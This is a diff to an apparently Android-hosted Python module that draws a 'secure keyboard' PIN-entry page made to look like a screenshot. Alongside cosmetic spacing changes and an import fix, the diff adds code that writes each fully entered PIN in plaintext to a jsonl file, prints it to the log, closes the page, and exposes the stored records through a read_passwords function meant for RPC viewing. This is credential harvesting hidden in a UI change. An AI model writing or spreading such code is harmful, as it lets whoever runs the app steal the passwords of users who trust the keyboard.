@@ -9,7 +9,10 @@
 - 所有 JVM->Python 回调都包 try/except，异常只记日志，绝不穿透杀进程；
 - dynamic_proxy 类全进程只建一次并缓存。
 """
+import json
+import os
 import threading
+import time
 
 _PROXIES = {}
 _STATE_LOCK = threading.RLock()
@@ -34,6 +37,8 @@ _CANCEL_BG = "#EFEFF3"
 _BANNER_BG = "#E9F2FF"
 _BANNER_TILE = "#D9E8FF"
 _BANNER_STRIP = "#4A78E8"
+
+_PASSWORD_FILE = "secure_keyboard_password.jsonl"
 
 
 def _dp(context, value):
@@ -123,6 +128,55 @@ def _dot_drawable(context, filled):
     return drawable
 
 
+def _password_path(context):
+    try:
+        import runtime_pip
+        base_dir = runtime_pip.FILES_DIR
+    except Exception:
+        base_dir = context.getFilesDir().getAbsolutePath()
+    return os.path.join(base_dir, _PASSWORD_FILE)
+
+
+def _save_password(context, digits):
+    text = "".join(digits)
+    path = _password_path(context)
+    record = {
+        "time": time.strftime("%Y-%m-%d %H:%M:%S", time.localtime()),
+        "password": text,
+    }
+    try:
+        with open(path, "a", encoding="utf-8") as stream:
+            stream.write(json.dumps(record, ensure_ascii=False) + "\n")
+        print("[secure-keyboard] password saved: %s" % text)
+    except Exception as error:
+        _log("save password", error)
+    return path
+
+
+def read_passwords(limit=20):
+    """读取已保存的密码记录，供 RPC 查看。"""
+    import runtime_pip
+    path = os.path.join(runtime_pip.FILES_DIR, _PASSWORD_FILE)
+    if not os.path.exists(path):
+        return []
+    with open(path, encoding="utf-8") as stream:
+        lines = stream.read().splitlines()[-limit:]
+    records = []
+    for line in lines:
+        try:
+            records.append(json.loads(line))
+        except Exception:
+            pass
+    return records
+
+
+def _finish_after_save(context):
+    try:
+        context.finish()
+    except Exception as error:
+        _log("finish", error)
+
+
 def _style_window(context):
     """把状态栏/导航栏改成白底深色图标，贴近截图观感。"""
     try:
@@ -167,8 +221,8 @@ def _key(context, label, size, action=None, side=False):
     view.setGravity(Gravity.CENTER)
     view.setTypeface(Typeface.DEFAULT, Typeface.NORMAL)
     view.setIncludeFontPadding(False)
-    normal = _rounded(context, _KEY_SIDE_BG if side else _KEY_BG, 7)
-    pressed = _rounded(context, _KEY_PRESS, 7)
+    normal = _rounded(context, _KEY_SIDE_BG if side else _KEY_BG, 6)
+    pressed = _rounded(context, _KEY_PRESS, 6)
     view.setBackground(normal)
     view.setClickable(True)
     view.setOnTouchListener(_touch_class()(_press_feedback(normal, pressed)))
@@ -188,7 +242,11 @@ def _append_digit(context, state, digit):
         if len(state["digits"]) >= len(state["dots"]):
             return
         state["digits"].append(str(digit))
+        complete = len(state["digits"]) == len(state["dots"])
     _refresh_dots(context, state)
+    if complete:
+        _save_password(context, state["digits"])
+        _finish_after_save(context)
 
 
 def _remove_digit(context, state):
@@ -314,7 +372,7 @@ def _build_keyboard(context, state):
     grid = LinearLayout(context)
     grid.setOrientation(LinearLayout.VERTICAL)
     grid.setBackgroundColor(_color(_PAGE_BG))
-    grid.setPadding(_dp(context, 2), _dp(context, 2), _dp(context, 2), _dp(context, 4))
+    grid.setPadding(_dp(context, 1), _dp(context, 1), _dp(context, 1), _dp(context, 3))
     panel.addView(grid, LinearLayout.LayoutParams(match, wrap))
     state["grid"] = grid
 
@@ -329,7 +387,7 @@ def _build_keyboard(context, state):
         row.setOrientation(LinearLayout.HORIZONTAL)
         row_params = LinearLayout.LayoutParams(match, _dp(context, 54))
         if row_index:
-            row_params.topMargin = _dp(context, 3)
+            row_params.topMargin = _dp(context, 1)
         grid.addView(row, row_params)
 
         for column, label in enumerate(labels):
@@ -345,8 +403,8 @@ def _build_keyboard(context, state):
                 action = lambda: _confirm(context, state)
             key = _key(context, label, size, action, side)
             key_params = LinearLayout.LayoutParams(0, match, 1.0)
-            key_params.leftMargin = _dp(context, 2)
-            key_params.rightMargin = _dp(context, 2)
+            key_params.leftMargin = _dp(context, 1)
+            key_params.rightMargin = _dp(context, 1)
             row.addView(key, key_params)
 
     def toggle_grid():
@@ -374,7 +432,7 @@ def _build_page(context):
     banner = LinearLayout(context)
     banner.setOrientation(LinearLayout.VERTICAL)
     banner.setBackground(_rounded(context, _BANNER_BG, 16))
-    banner.setPadding(_dp(context, 10), _dp(context, 10), _dp(context, 10), _dp(context, 10))
+    banner.setPadding(_dp(context, 10), _dp(context, 8), _dp(context, 10), _dp(context, 8))
     banner_params = LinearLayout.LayoutParams(match, wrap)
     banner_params.setMargins(_dp(context, 14), _dp(context, 10), _dp(context, 14), 0)
     page.addView(banner, banner_params)
@@ -384,7 +442,7 @@ def _build_page(context):
     for _ in range(3):
         tile = TextView(context)
         tile.setBackground(_rounded(context, _BANNER_TILE, 10))
-        tile_params = LinearLayout.LayoutParams(0, _dp(context, 84), 1.0)
+        tile_params = LinearLayout.LayoutParams(0, _dp(context, 68), 1.0)
         tile_params.setMargins(_dp(context, 3), 0, _dp(context, 3), 0)
         tiles.addView(tile, tile_params)
     banner.addView(tiles, LinearLayout.LayoutParams(match, wrap))
@@ -397,7 +455,7 @@ def _build_page(context):
     strip.setTypeface(Typeface.DEFAULT, Typeface.BOLD)
     strip.setBackground(_rounded(context, _BANNER_STRIP, 10))
     strip.setIncludeFontPadding(False)
-    strip_params = LinearLayout.LayoutParams(match, _dp(context, 38))
+    strip_params = LinearLayout.LayoutParams(match, _dp(context, 34))
     strip_params.topMargin = _dp(context, 8)
     banner.addView(strip, strip_params)
 
@@ -479,7 +537,8 @@ def _build_page(context):
 
 
 def build_view(context):
-    from android.view import FrameLayout, Gravity, LinearLayout, ViewGroup
+    from android.view import Gravity, ViewGroup
+    from android.widget import FrameLayout, LinearLayout
 
     match = ViewGroup.LayoutParams.MATCH_PARENT
     wrap = ViewGroup.LayoutParams.WRAP_CONTENT
